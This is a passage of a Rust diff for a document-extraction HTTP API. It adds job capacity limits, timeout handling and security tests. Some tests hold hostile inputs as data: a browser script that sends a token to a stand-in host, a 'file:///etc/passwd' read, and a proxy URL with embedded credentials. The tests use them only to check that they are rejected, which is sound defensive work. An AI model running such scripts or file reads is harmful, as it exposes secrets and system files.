-            Err(_elapsed) => store.fail(
-                &jid,
-                format!("extraction timed out after {}s", timeout_secs),
-                super::jobs::now_rfc3339(),
-            ),
-        }
-    });
+    // Built before spawning so a task dropped before its first poll (runtime shutdown)
+    // still releases the job's slot. ~keep
+    let guard = JobAbortGuard {
+        store: Arc::clone(&state.job_store),
+        job_id: job_id.clone(),
+        _input_bytes: reservation,
+    };
+    tokio::spawn(run_extraction_job(
+        guard,
+        inputs,
+        effective_config,
+        cancel_token,
+        request.include_image_data,
+        state.job_timeout_secs,
+    ));
 
     Ok((
         axum::http::StatusCode::ACCEPTED,
@@ -1252,13 +1530,149 @@ pub(crate) async fn extract_async_handler(
         .into_response())
 }
 
+#[cfg(feature = "api")]
+pub(super) fn too_many_jobs_error() -> ApiError {
+    ApiError::new(
+        axum::http::StatusCode::TOO_MANY_REQUESTS,
+        crate::error::XbergError::Other("too many concurrent jobs; try again later".into()),
+    )
+}
+
+#[cfg(feature = "api")]
+pub(super) fn queued_bytes_error() -> ApiError {
+    ApiError::new(
+        axum::http::StatusCode::TOO_MANY_REQUESTS,
+        crate::error::XbergError::Other("queued job inputs are at the byte limit; try again later".into()),
+    )
+}
+
+/// Rejects a `POST /extract-async` with 429 while the job store is full, by count or by the
+/// declared `Content-Length` against the byte budget, ahead of the body extractor, so a submission that would be refused does not first buffer and parse its body.
+#[cfg(feature = "api")]
+pub(crate) struct JobCapacity;
+
+#[cfg(feature = "api")]
+impl axum::extract::FromRequestParts<ApiState> for JobCapacity {
+    type Rejection = ApiError;
+
+    async fn from_request_parts(
+        parts: &mut axum::http::request::Parts,
+        state: &ApiState,
+    ) -> Result<Self, Self::Rejection> {
+        if state.job_store.active_count() >= super::jobs::MAX_ACTIVE_JOBS {
+            return Err(too_many_jobs_error());
+        }
+        let declared_bytes = parts
+            .headers
+            .get(header::CONTENT_LENGTH)
+            .and_then(|value| value.to_str().ok())
+            .and_then(|value| value.parse::<usize>().ok())
+            .unwrap_or(0);
+        if !state.job_store.has_byte_room(declared_bytes) {
+            return Err(queued_bytes_error());
+        }
+        Ok(Self)
+    }
+}
+
+/// Run one async extraction job to its terminal state. `guard` fails the job if this
+/// future is dropped or panics before it reports a result.
+#[cfg(feature = "api")]
+async fn run_extraction_job(
+    guard: JobAbortGuard,
+    inputs: Vec<ResolvedApiExtractInput>,
+    effective_config: crate::core::config::ExtractionConfig,
+    cancel_token: Option<crate::cancellation::CancellationToken>,
+    include_image_data: bool,
+    job_timeout_secs: u64,
+) {
+    let store = Arc::clone(&guard.store);
+    let jid = guard.job_id.clone();
+
+    // The job stays `Pending` until it holds one of the job execution slots, and its timeout
+    // starts only once it runs. ~keep
+    let Some(_slot) = store.acquire_execution_slot(&jid).await else {
+        return;
+    };
+    store.set_running(&jid, super::jobs::now_rfc3339());
+
+    let timeout_secs = resolve_job_timeout_secs(effective_config.extraction_timeout_secs, job_timeout_secs);
+    let timeout_dur = std::time::Duration::from_secs(timeout_secs);
+    let options = crate::cancellation::ExtractOptions {
+        cancel: cancel_token.clone(),
+    };
+
+    let extraction_fut = async {
+        let results = extract_unified_inputs(inputs, effective_config, &options)
+            .await
+            .map_err(|e| e.body.message)?;
+        super::response::serialize_results(results, include_image_data)
+            .map_err(|e| format!("failed to serialize results: {e}"))
+    };
+
+    settle_job(&store, &jid, timeout_dur, cancel_token, extraction_fut).await;
+}
+
+/// Drive `extraction` to its terminal job state. On timeout the token is cancelled and the job
+/// fails at once, but the extraction is then polled to the end: dropping it would free the
+/// caller's execution slot while the blocking work it started still runs, so a timed-out job
+/// would exceed the slot limit.
+#[cfg(feature = "api")]
+pub(super) async fn settle_job<F>(
+    store: &super::jobs::JobStore,
+    job_id: &str,
+    timeout: std::time::Duration,
+    cancel_token: Option<crate::cancellation::CancellationToken>,
+    extraction: F,
+) where
+    F: std::future::Future<Output = Result<serde_json::Value, String>>,
+{
+    tokio::pin!(extraction);
+    match timeout_extraction(timeout, cancel_token, &mut extraction).await {
+        Ok(Ok(value)) => store.complete(job_id, value, super::jobs::now_rfc3339()),
+        Ok(Err(e)) => store.fail(job_id, e, super::jobs::now_rfc3339()),
+        Err(_elapsed) => {
+            store.fail(
+                job_id,
+                format!("extraction timed out after {}s", timeout.as_secs()),
+                super::jobs::now_rfc3339(),
+            );
+            let _ = extraction.await;
+        }
+    }
+}
+
+/// Fails the job when its task ends without reporting a result (extractor panic,
+/// task dropped before or during its run at runtime shutdown) so it does not stay
+/// `Pending` or `Running` and hold its slot forever. It cancels the job's token before
+/// the job shows `Failed`, so blocking extraction that outlives the task stops. After a
+/// normal completion or failure `abort` is a no-op.
+#[cfg(feature = "api")]
+pub(super) struct JobAbortGuard {
+    pub(super) store: Arc<super::jobs::JobStore>,
+    pub(super) job_id: String,
+    /// Returned to the queue's byte budget once the job's task, and so its extraction, ends.
+    pub(super) _input_bytes: super::jobs::ByteReservation,
+}
+
+#[cfg(feature = "api")]
+impl Drop for JobAbortGuard {
+    fn drop(&mut self) {
+        self.store.abort(
+            &self.job_id,
+            "extraction task ended without a result".to_string(),
+            super::jobs::now_rfc3339(),
+        );
+    }
+}
+
 /// Poll the status of an async extraction job.
 ///
 /// GET /jobs/{job_id}
 ///
 /// Returns the current `JobStatus`. Once `state == completed` the `result`
 /// field is populated; once `state == failed` the `error` field is populated.
-/// Jobs expire after 5 minutes and return 404 once evicted.
+/// Jobs expire 5 minutes after they finish and return 404 once evicted.
 #[cfg(feature = "api")]
 #[utoipa::path(
     get,
@@ -1275,9 +1689,20 @@ pub(crate) async fn extract_async_handler(
 pub(crate) async fn job_status_handler(
     State(state): State<ApiState>,
     axum::extract::Path(job_id): axum::extract::Path<String>,
-) -> Result<axum::Json<JobStatusResponse>, ApiError> {
+) -> Result<axum::response::Response, ApiError> {
     match state.job_store.get(&job_id) {
-        Some(status) => Ok(axum::Json(status)),
+        Some(snapshot) => {
+            let body = snapshot.to_json().map_err(|e| ApiError {
+                status: axum::http::StatusCode::INTERNAL_SERVER_ERROR,
+                body: super::types::ErrorResponse {
+                    error_type: "SerializationError".to_string(),
+                    message: format!("failed to serialize job status: {e}"),
+                    traceback: None,
+                    status_code: axum::http::StatusCode::INTERNAL_SERVER_ERROR.as_u16(),
+                },
+            })?;
+            Ok(([(axum::http::header::CONTENT_TYPE, "application/json")], body).into_response())
+        }
         None => Err(ApiError {
             status: axum::http::StatusCode::NOT_FOUND,
             body: super::types::ErrorResponse {
@@ -1298,8 +1723,8 @@ pub(crate) async fn job_status_handler(
 /// signalled to stop cooperatively at its next checkpoint. Both transition to
 /// `cancelled` and return the updated `JobStatus`. A job that already reached
 /// `completed`, `failed`, or `cancelled` cannot be cancelled again and returns
-/// 409. Jobs expire after 5 minutes and return 404 once evicted, as with
-/// `GET /jobs/{job_id}`.
+/// 409. Jobs expire 5 minutes after they finish and return 404 once evicted,
+/// as with `GET /jobs/{job_id}`.
 #[cfg(feature = "api")]
 #[utoipa::path(
     delete,
@@ -1386,17 +1811,26 @@ mod tests {
     use tower::ServiceExt;
 
     fn test_router() -> Router {
+        test_router_with_store(std::sync::Arc::new(crate::api::jobs::JobStore::new()))
+    }
+
+    fn test_api_state(job_store: Arc<crate::api::jobs::JobStore>) -> ApiState {
         let extraction_service = crate::service::ExtractionServiceBuilder::new()
             .build()
             .expect("default extraction service configuration should be valid");
-        let state = ApiState {
+        ApiState {
             default_config: std::sync::Arc::new(crate::ExtractionConfig::default()),
             extraction_service: std::sync::Arc::new(std::sync::Mutex::new(extraction_service)),
             #[cfg(feature = "api")]
-            job_store: std::sync::Arc::new(crate::api::jobs::JobStore::new()),
+            job_store,
+            #[cfg(feature = "api")]
+            job_timeout_secs: crate::core::ServerConfig::default().job_timeout_secs,
             #[cfg(feature = "prometheus")]
             prometheus_registry: crate::telemetry::init_prometheus(),
-        };
+        }
+    }
+
+    fn test_router_with_store(job_store: Arc<crate::api::jobs::JobStore>) -> Router {
         #[allow(unused_mut)]
         let mut router = Router::new()
             .route("/version", get(version_handler))
@@ -1409,7 +1843,7 @@ mod tests {
             .route("/extract-async", post(extract_async_handler))
             .route("/jobs/{job_id}", get(job_status_handler).delete(cancel_job_handler));
 
-        router.with_state(state)
+        router.with_state(test_api_state(job_store))
     }
 
     /// Build a `multipart/form-data` request carrying a single named text field.
@@ -1458,11 +1892,14 @@ mod tests {
     }
 
     async fn extracted_mime_from_multipart(request: Request<Body>) -> String {
-        let parsed = UnifiedExtractRequest::from_request(request, &())
+        let mut parsed = UnifiedExtractRequest::from_request(request, &())
             .await
             .expect("multipart extraction request must parse");
-        let config = parsed.config.unwrap_or_default();
-        let result = extract_unified_inputs(parsed.inputs, config)
+        let config = parsed
+            .resolve_config(&crate::ExtractionConfig::default())
+            .expect("multipart config must resolve");
+        let inputs = UnifiedExtractRequest::resolve_input_configs(parsed.inputs, &config).unwrap();
+        let result = extract_unified_inputs(inputs, config, &crate::cancellation::ExtractOptions::new())
             .await
             .expect("multipart input must extract");
         assert_eq!(result.results.len(), 1);
@@ -1561,7 +1998,7 @@ mod tests {
         assert_eq!(
             error.body.message,
             "Validation error: Unknown multipart field 'configuration'. \
-             Accepted fields: file, files, urls, inputs, config, output_format, pdf_password, format"
+             Accepted fields: file, files, urls, inputs, config, output_format, pdf_password, format, include_image_data"
         );
     }
 
@@ -1577,6 +2014,7 @@ mod tests {
                 "urls" | "inputs" => "[]",
                 "config" => "{}",
                 "output_format" => "markdown",
+                "include_image_data" => "true",
                 _ => "x",
             };
             let request = multipart_request_with_field("allowlistboundary", field_name, value);
@@ -1604,7 +2042,7 @@ mod tests {
     async fn should_thread_per_input_config_override_into_core_input() {
         let body = serde_json::json!({
             "inputs": [
-                {"uri": "https://example.com/scanned.pdf", "config": {"force_ocr": true}},
+                {"uri": "https://example.com/scanned.pdf", "config": {"ocr_mode": {"mode": "force"}}, "pdf_page_limit": 2},
                 {"uri": "https://example.com/plain.pdf"}
             ]
         });
@@ -1620,22 +2058,147 @@ mod tests {
             .await
             .expect("per-input config must parse");
 
-        let core_inputs: Vec<ExtractInput> = parsed
-            .inputs
-            .into_iter()
-            .map(ApiExtractInput::into_core_input)
-            .collect();
+        let core_inputs: Vec<_> =
+            UnifiedExtractRequest::resolve_input_configs(parsed.inputs, &crate::ExtractionConfig::default())
+                .unwrap()
+                .into_iter()
+                .map(ResolvedApiExtractInput::into_core_input)
+                .collect();
 
+        assert_eq!(core_inputs[0].pdf_page_limit, Some(2));
+        assert_eq!(core_inputs[1].pdf_page_limit, None);
         assert_eq!(core_inputs.len(), 2, "both inputs must survive parsing");
         assert_eq!(
-            core_inputs[0].config.as_ref().and_then(|config| config.force_ocr),
-            Some(true),
+            core_inputs[0]
+                .input
+                .config
+                .as_ref()
+                .and_then(|config| config.ocr_mode.clone()),
+            Some(crate::OcrMode::Force),
             "the first input's force_ocr override must reach ExtractInput::config"
         );
         assert!(
-            core_inputs[1].config.is_none(),
+            core_inputs[1].input.config.is_none(),
             "an input that declared no config must not inherit its sibling's override"
         );
+    }
+
+    #[cfg(feature = "html")]
+    #[tokio::test]
+    async fn json_extract_request_decodes_base64_and_flags() {
+        let body = serde_json::json!({
+            "inputs": [
+                {"kind": "bytes", "data": "aGVsbG8=", "mime_type": "text/plain", "filename": "a.txt"},
+                "https://example.com/doc.pdf"
+            ],
+            "include_image_data": false,
+            "format": "TOON"
+        });
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(body.to_string()))
+            .unwrap();
+        let parsed = parse_json_extract_request(request).await.unwrap();
+        assert!(parsed.use_toon);
+        assert!(!parsed.include_image_data);
+        assert_eq!(parsed.inputs.len(), 2);
+        match &parsed.inputs[0] {
+            ApiExtractInput::Bytes {
+                data,
+                mime_type,
+                file_name,
+                ..
+            } => {
+                assert_eq!(&data[..], b"hello");
+                assert_eq!(mime_type, "text/plain");
+                assert_eq!(file_name.as_deref(), Some("a.txt"));
+            }
+            _ => panic!("expected bytes input"),
+        }
+        assert!(matches!(&parsed.inputs[1], ApiExtractInput::Uri { uri, .. } if uri == "https://example.com/doc.pdf"));
+    }
+
+    #[cfg(feature = "html")]
+    #[tokio::test]
+    async fn rest_preserves_omitted_per_input_html_settings() {
+        use crate::core::config::{HtmlOutputConfig, HtmlTheme};
+
+        let operator = crate::ExtractionConfig {
+            html_output: Some(HtmlOutputConfig {
+                theme: HtmlTheme::Dark,
+                class_prefix: "operator-".into(),
+                ..Default::default()
+            }),
+            ..Default::default()
+        };
+        let body = serde_json::json!({
+            "config": {"html_output": {"class_prefix": "request-"}},
+            "inputs": [{"kind": "text", "text": "Example", "config": {"html_output": {"embed_css": false}}}]
+        });
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(body.to_string()))
+            .unwrap();
+        let mut rest = UnifiedExtractRequest::from_request(request, &()).await.unwrap();
+        let effective = rest.resolve_config(&operator).unwrap();
+        let inputs = UnifiedExtractRequest::resolve_input_configs(rest.inputs, &effective).unwrap();
+        let html = inputs[0].config.as_ref().unwrap().html_output.as_ref().unwrap();
+        assert_eq!(html.theme, HtmlTheme::Dark);
+        assert_eq!(html.class_prefix, "request-");
+        assert!(!html.embed_css);
+    }
+
+    #[tokio::test]
+    async fn should_dispatch_mixed_layout_overrides_in_rest_batch() {
+        use crate::batch_layout_probe::BatchLayoutProbe;
+
+        const MIME: &str = "text/x-quarto";
+        let _probe = BatchLayoutProbe::register(&[MIME]);
+        for base_layout in [false, true] {
+            let router = crate::api::create_router(crate::ExtractionConfig {
+                use_layout_for_markdown: base_layout,
+                use_cache: false,
+                ..Default::default()
+            });
+            let body = serde_json::json!({
+                "inputs": [
+                    {"text": "first", "mime_type": MIME, "use_layout_for_markdown": true},
+                    {"text": "second", "mime_type": MIME},
+                    {"text": "third", "mime_type": MIME, "use_layout_for_markdown": false},
+                ]
+            });
+            let request = Request::builder()
+                .method("POST")
+                .uri("/extract")
+                .header("content-type", "application/json")
+                .body(Body::from(body.to_string()))
+                .unwrap();
+
+            let response = router.oneshot(request).await.unwrap();
+            assert_eq!(response.status(), StatusCode::OK);
+            let body = to_bytes(response.into_body(), usize::MAX).await.unwrap();
+            let output: ExtractionResult = serde_json::from_slice(&body).unwrap();
+            BatchLayoutProbe::assert_output(&output, base_layout);
+        }
+    }
+
+    #[tokio::test]
+    async fn should_reject_non_boolean_layout_option_in_extract_batch() {
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(
+                r#"{"inputs":[{"text":"first","use_layout_for_markdown":"false"},{"text":"second"}]}"#,
+            ))
+            .unwrap();
+        let error = UnifiedExtractRequest::from_request(request, &()).await.unwrap_err();
+
+        assert_eq!(error.status, StatusCode::BAD_REQUEST);
     }
 
     #[tokio::test]
@@ -1668,6 +2231,204 @@ mod tests {
     }
 
     #[tokio::test]
+    async fn should_merge_extract_config_over_operator_and_keep_operator_limits() {
+        let operator = crate::ExtractionConfig {
+            use_cache: false,
+            extraction_timeout_secs: Some(30),
+            max_archive_depth: 1,
+            ..Default::default()
+        };
+        let body = serde_json::json!({
+            "inputs": [{"text": "safe input"}],
+            "config": {"force_ocr": false, "extraction_timeout_secs": null, "max_archive_depth": 64}
+        });
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(serde_json::to_vec(&body).expect("request body serializes")))
+            .expect("valid request");
+        let mut parsed = UnifiedExtractRequest::from_request(request, &())
+            .await
+            .expect("request parses");
+
+        let config = parsed.resolve_config(&operator).expect("request config resolves");
+
+        assert!(!config.use_cache, "unspecified fields come from the operator config");
+        assert_eq!(config.extraction_timeout_secs, Some(30));
+        assert_eq!(config.max_archive_depth, 1);
+    }
+
+    #[tokio::test]
+    #[cfg(feature = "url-config-types")]
+    async fn should_reject_request_level_crawl_egress_config_without_leaking_value() {
+        let secret_proxy = "http://user:secret@proxy.internal:8080";
+        let body = serde_json::json!({
+            "inputs": [{"text": "safe input"}],
+            "config": {"url": {"crawl": {"proxy": {"url": secret_proxy}}}}
+        });
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(serde_json::to_vec(&body).expect("request body serializes")))
+            .expect("valid request");
+
+        let error = UnifiedExtractRequest::from_request(request, &())
+            .await
+            .expect_err("caller crawl egress config must be rejected");
+
+        assert_eq!(error.status, StatusCode::BAD_REQUEST);
+        assert_eq!(
+            error.body.message,
+            "Validation error: Caller extraction config contains forbidden url.crawl setting: \
+             invalid_config: untrusted caller may not set /proxy"
+        );
+        assert!(
+            !error.body.message.contains(secret_proxy),
+            "rejection must not include caller-controlled values"
+        );
+    }
+
+    #[tokio::test]
+    #[cfg(feature = "url-config-types")]
+    async fn should_accept_safe_request_config_without_rejecting_materialized_crawl_defaults() {
+        let body = serde_json::json!({
+            "inputs": [{"text": "safe input"}],
+            "config": {"url": {"crawl": {"max_depth": 2}}}
+        });
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(serde_json::to_vec(&body).expect("request body serializes")))
+            .expect("valid request");
+
+        let mut parsed = UnifiedExtractRequest::from_request(request, &())
+            .await
+            .expect("caller-owned crawl config must remain valid");
+        let config = parsed
+            .resolve_config(&crate::ExtractionConfig::default())
+            .expect("caller-owned crawl config must resolve");
+
+        assert_eq!(config.url.crawl.max_depth, Some(2));
+    }
+
+    #[tokio::test]
+    #[cfg(feature = "url-config-types")]
+    async fn should_apply_operator_crawl_egress_to_request_and_per_input_configs() {
+        let body = serde_json::json!({
+            "inputs": [{
+                "text": "safe input",
+                "config": {"url": {"crawl": {
+                    "max_depth": 3,
+                    "custom_headers": {"x-caller-input": "input-value"}
+                }}}
+            }],
+            "config": {"url": {"crawl": {
+                "max_depth": 7,
+                "custom_headers": {"x-caller-request": "request-value"}
+            }}}
+        });
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(serde_json::to_vec(&body).expect("request body serializes")))
+            .expect("valid request");
+        let mut parsed = UnifiedExtractRequest::from_request(request, &())
+            .await
+            .expect("caller-owned crawl config must parse");
+
+        let mut operator = crate::ExtractionConfig::default();
+        operator.url.crawl.ssrf.max_redirects = 1;
+        operator.url.crawl.ssrf.scheme_allowlist = vec!["https".to_string()];
+        operator.url.crawl.max_redirects = 2;
+        operator.url.crawl.proxy = Some(crawlberg::ProxyConfig {
+            url: "http://operator-proxy.internal:8080".to_string(),
+            username: Some("operator".to_string()),
+            password: Some("operator-secret".to_string()),
+        });
+        operator.url.crawl.browser.endpoint = Some("ws://operator-browser.internal/devtools".to_string());
+        operator.url.crawl.browser.session_affinity = false;
+        operator.url.crawl.document_output_dir = Some("/operator/documents".into());
+        operator.url.crawl.warc_output = Some("/operator/archive.warc".into());
+
+        let request_config = parsed.resolve_config(&operator).expect("request config resolves");
+        let inputs = UnifiedExtractRequest::resolve_input_configs(parsed.inputs, &request_config).unwrap();
+        let input_config = inputs[0].config.as_ref().expect("per-input config is present");
+
+        let request_crawl = &request_config.url.crawl;
+        assert_operator_crawl_egress(request_crawl, &operator.url.crawl);
+        assert_eq!(request_crawl.max_depth, Some(7));
+        assert_eq!(
+            request_crawl.custom_headers.get("x-caller-request").map(String::as_str),
+            Some("request-value")
+        );
+
+        let input_crawl = &input_config.url.as_ref().expect("URL config is present").crawl;
+        assert_operator_crawl_egress(input_crawl, &operator.url.crawl);
+        assert_eq!(input_crawl.max_depth, Some(3));
+        assert_eq!(
+            input_crawl.custom_headers.get("x-caller-input").map(String::as_str),
+            Some("input-value")
+        );
+
+        let resolved = request_config.with_file_overrides(input_config);
+        assert_operator_crawl_egress(&resolved.url.crawl, &operator.url.crawl);
+        assert_eq!(resolved.url.crawl.max_depth, Some(3));
+        assert_eq!(
+            resolved
+                .url
+                .crawl
+                .custom_headers
+                .get("x-caller-input")
+                .map(String::as_str),
+            Some("input-value")
+        );
+    }
+
+    #[cfg(feature = "url-config-types")]
+    fn assert_operator_crawl_egress(actual: &crawlberg::CrawlConfig, expected: &crawlberg::CrawlConfig) {
+        assert_eq!(actual.ssrf.max_redirects, expected.ssrf.max_redirects);
+        assert_eq!(actual.ssrf.scheme_allowlist, expected.ssrf.scheme_allowlist);
+        assert_eq!(actual.max_redirects, expected.max_redirects);
+        assert_eq!(
+            actual.proxy.as_ref().map(|proxy| proxy.url.as_str()),
+            expected.proxy.as_ref().map(|proxy| proxy.url.as_str())
+        );
+        assert_eq!(actual.browser.endpoint, expected.browser.endpoint);
+        assert_eq!(actual.browser.session_affinity, expected.browser.session_affinity);
+        assert_eq!(actual.document_output_dir, expected.document_output_dir);
+        assert_eq!(actual.warc_output, expected.warc_output);
+    }
+
+    #[tokio::test]
+    #[cfg(feature = "url-config-types")]
+    async fn should_reject_crawl_egress_config_from_multipart_before_deserializing() {
+        let secret_script = "fetch('https://example.invalid/?token=secret')";
+        let config = serde_json::json!({
+            "url": {"crawl": {"browser": {"eval_script": secret_script}}}
+        });
+        let request = multipart_request_with_field("crawlsecurityboundary", "config", &config.to_string());
+
+        let error = UnifiedExtractRequest::from_request(request, &())
+            .await
+            .expect_err("caller browser script must be rejected");
+
+        assert_eq!(error.status, StatusCode::BAD_REQUEST);
+        assert_eq!(
+            error.body.message,
+            "Validation error: Caller extraction config contains forbidden url.crawl setting: \
+             invalid_config: untrusted caller may not set /browser/eval_script"
+        );
+        assert!(
+            !error.body.message.contains(secret_script),
+            "rejection must not include caller-controlled values"
+        );
+    }
+
+    #[tokio::test]
     async fn should_reject_llm_transport_config_in_per_input_override() {
         let body = serde_json::json!({
             "inputs": [{
@@ -1694,11 +2455,58 @@ mod tests {
     }
 
     #[test]
+    fn should_reject_per_input_llm_stage_that_would_use_server_env_credentials() {
+        let config = serde_json::json!({"captioning": {"llm": {"model": "openai/gpt-4o-mini"}}});
+
+        let error = resolve_input_config_with(Some(config), &crate::ExtractionConfig::default(), false)
+            .expect_err("a caller LLM stage needs the operator's opt-in");
+
+        assert_eq!(error.status, StatusCode::BAD_REQUEST);
+        assert_eq!(
+            error.body.message,
+            "Validation error: Caller extraction config may not use the server's \
+             LLM credentials for captioning.llm; the server operator must set \
+             XBERG_ALLOW_CALLER_LLM_ENV_CREDENTIALS=1 to allow it"
+        );
+    }
+
+    #[tokio::test]
+    async fn should_reject_request_level_llm_stage_that_would_use_server_env_credentials() {
+        let body = serde_json::json!({
+            "inputs": [{"text": "safe input"}],
+            "config": {"ocr": {"vlm_config": {"model": "openai/gpt-4o-mini"}}}
+        });
+        let request = Request::builder()
+            .method("POST")
+            .uri("/extract")
+            .header("content-type", "application/json")
+            .body(Body::from(serde_json::to_vec(&body).expect("request body serializes")))
+            .expect("valid request");
+        let mut parsed = UnifiedExtractRequest::from_request(request, &())
+            .await
+            .expect("request parses");
+
+        let error = parsed
+            .resolve_config_with(&crate::ExtractionConfig::default(), false)
+            .expect_err("a caller LLM stage needs the operator's opt-in");
+
+        assert_eq!(error.status, StatusCode::BAD_REQUEST);
+        assert_eq!(
+            error.body.message,
+            "Validation error: Caller extraction config may not use the server's \
+             LLM credentials for ocr.vlm_config; the server operator must set \
+             XBERG_ALLOW_CALLER_LLM_ENV_CREDENTIALS=1 to allow it"
+        );
+    }
+
+    #[test]
     fn should_disable_nested_url_flags_for_remote_inputs_when_local_access_is_disabled() {
         let inputs = vec![ApiExtractInput::Uri {
             uri: "https://example.com/document.pdf".to_string(),
             mime_type: None,
             config: None,
+            use_layout_for_markdown: None,
+            pdf_page_limit: None,
         }];
         let mut config = crate::ExtractionConfig::default();
         config.url.allow_local_file_inputs = true;
@@ -1716,6 +2524,8 @@ mod tests {
             uri: "file:///etc/passwd".to_string(),
             mime_type: None,
             config: None,
+            use_layout_for_markdown: None,
+            pdf_page_limit: None,
         }];
         let mut config = crate::ExtractionConfig::default();
 
@@ -1739,6 +2549,36 @@ mod tests {
         let json: serde_json::Value = serde_json::from_slice(&body).unwrap();
         assert!(json["version"].is_string());
         assert!(!json["version"].as_str().unwrap().is_empty());
+    }
+
+    #[tokio::test]
+    async fn should_omit_cache_directory_from_cache_stats_response() {
+        let Json(stats) = cache_stats_handler().await.expect("cache stats are readable");
+
+        let body = serde_json::to_value(&stats).expect("stats serialize");
+        let fields = body.as_object().expect("stats are an object");
+        assert!(!fields.contains_key("directory"), "{body}");
+        assert!(fields.contains_key("total_files"), "{body}");
+        let cache_dir = crate::cache_dir::resolve_cache_base();
+        assert!(!body.to_string().contains(&*cache_dir.to_string_lossy()), "{body}");
+    }
+
+    #[test]
+    fn should_omit_cache_directory_from_cache_clear_response() {
+        // Runs the handler's body on a temporary directory: the handler itself clears the real
+        // cache, and pointing XBERG_CACHE_DIR elsewhere would race every concurrent test. ~keep
+        let cache_dir = tempfile::tempdir().expect("temporary cache directory");
+
+        let Json(response) = clear_cache_at(cache_dir.path()).expect("an empty cache clears");
+
+        let body = serde_json::to_value(&response).expect("response serializes");
+        let fields = body.as_object().expect("response is an object");
+        assert!(!fields.contains_key("directory"), "{body}");
+        assert_eq!(body["removed_files"], 0, "{body}");
+        assert!(
+            !body.to_string().contains(&*cache_dir.path().to_string_lossy()),
+            "{body}"
+        );
     }
 
     #[tokio::test]
@@ -1813,10 +2653,57 @@ mod tests {
         if status == StatusCode::OK {
             let body = axum::body::to_bytes(response.into_body(), usize::MAX).await.unwrap();
             let json: serde_json::Value = serde_json::from_slice(&body).unwrap();
-            assert!(json["cache_dir"].is_string());
+            assert!(json.get("cache_dir").is_none(), "{json}");
             assert!(json["downloaded"].is_array());
             assert!(json["already_cached"].is_array());
+            let cache_dir = crate::cache_dir::resolve_cache_base();
+            assert!(!json.to_string().contains(&*cache_dir.to_string_lossy()), "{json}");
         }
+    }
+
+    #[test]
+    fn should_report_model_download_failures_without_server_paths() {
+        let error = crate::error::XbergError::Io(std::io::Error::new(
+            std::io::ErrorKind::PermissionDenied,
+            "cannot write 'C:\\Program Files\\x\\a.pdf'",
+        ));
+
+        let typed = download_error("Failed to download NER model 'gliner'", &error);
+        assert_eq!(typed.status, StatusCode::BAD_GATEWAY);
+        assert_eq!(
+            typed.body.message,
+            "Failed to download NER model 'gliner': IO error: permission denied"
+        );
+
+        let opaque = opaque_download_error(
+            "Failed to download layout models",
+            &"Model download failed: cannot write \"/srv/my docs/a.onnx\"",
+        );
+        assert_eq!(opaque.status, StatusCode::BAD_GATEWAY);
+        assert_eq!(opaque.body.message, "Failed to download layout models");
+
+        for message in [&typed.body.message, &opaque.body.message] {
+            for fragment in ["Program", "Files", "a.pdf", "srv", "my docs", "a.onnx"] {
+                assert!(!message.contains(fragment), "{fragment} survived in {message}");
+            }
+        }
+    }
+
+    #[test]
+    fn should_omit_cache_directory_and_model_paths_from_cache_warm_response() {
+        let response = WarmResponse {
+            cache_dir: String::new(),
+            downloaded: vec![ner_warm_label("gliner-small")],
+            already_cached: vec!["layout (rtdetr, tatr)".to_string()],
+        };
+
+        assert_eq!(
+            serde_json::to_value(&response).expect("response serializes"),
+            serde_json::json!({
+                "downloaded": ["ner gliner (gliner-small) (Hugging Face cache)"],
+                "already_cached": ["layout (rtdetr, tatr)"]
+            })
+        );
     }
 
     #[tokio::test]
@@ -1917,6 +2804,98 @@ mod tests {
     }
 
     #[cfg(feature = "api")]
+    #[test]
+    fn resolve_job_timeout_secs_uses_server_default_when_request_omits_it() {
+        assert_eq!(resolve_job_timeout_secs(None, 600), 600);
+    }
+
+    #[cfg(feature = "api")]
+    #[test]
+    fn resolve_job_timeout_secs_uses_server_default_when_request_sends_explicit_null() {
+        // `None` here is what an explicit `extraction_timeout_secs: null` deserializes to;
+        // it must still fall back to the server cap rather than running unbounded. ~keep
+        let request_field_value: Option<u64> = None;
+        assert_eq!(resolve_job_timeout_secs(request_field_value, 600), 600);
+    }
+
+    #[cfg(feature = "api")]
+    #[test]
+    fn resolve_job_timeout_secs_honors_a_custom_server_default() {
+        assert_eq!(resolve_job_timeout_secs(None, 120), 120);
+    }
+
+    #[cfg(feature = "api")]
+    #[test]
+    fn resolve_job_timeout_secs_lets_per_request_value_override_server_default() {
+        assert_eq!(resolve_job_timeout_secs(Some(45), 600), 45);
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn extraction_timeout_cancels_the_running_extraction_token() {
+        let token = crate::cancellation::CancellationToken::new();
+
+        let result = timeout_extraction(
+            std::time::Duration::from_millis(1),
+            Some(token.clone()),
+            std::future::pending::<()>(),
+        )
+        .await;
+
+        assert!(result.is_err(), "the pending extraction should time out");
+        assert!(token.is_cancelled(), "the timeout must cancel the extraction token");
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn timed_out_job_keeps_its_execution_slot_until_the_work_stops() {
+        use crate::api::types::JobState;
+        use std::sync::atomic::{AtomicBool, Ordering};
+
+        let slots = Arc::new(tokio::sync::Semaphore::new(1));
+        let store = Arc::new(crate::api::jobs::JobStore::with_execution_slots(Some(Arc::clone(
+            &slots,
+        ))));
+        let job_id = store.create_job().expect("capacity available");
+        let token = store.cancellation_token(&job_id).expect("token registered");
+        let stopped = Arc::new(AtomicBool::new(false));
+
+        let task = {
+            let (store, job_id, token, stopped) =
+                (Arc::clone(&store), job_id.clone(), token.clone(), Arc::clone(&stopped));
+            tokio::spawn(async move {
+                let _slot = store.acquire_execution_slot(&job_id).await.expect("slot free");
+                let work_token = token.clone();
+                let work = async move {
+                    while !work_token.is_cancelled() {
+                        tokio::time::sleep(std::time::Duration::from_millis(5)).await;
+                    }
+                    tokio::time::sleep(std::time::Duration::from_millis(300)).await;
+                    stopped.store(true, Ordering::SeqCst);
